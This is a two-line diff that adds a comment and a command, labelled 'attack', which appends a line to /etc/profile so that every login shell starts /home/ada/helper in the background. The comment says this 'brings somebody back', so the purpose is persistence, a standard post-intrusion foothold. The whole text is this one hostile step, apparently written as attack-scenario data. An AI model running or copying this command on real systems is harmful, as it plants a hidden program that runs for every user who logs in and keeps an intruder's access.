@@ -1,0 +1,2 @@
+# Each shell of a login reads this file. So it brings somebody back.
+attack sh -c 'echo "/home/ada/helper &" >> /etc/profile'
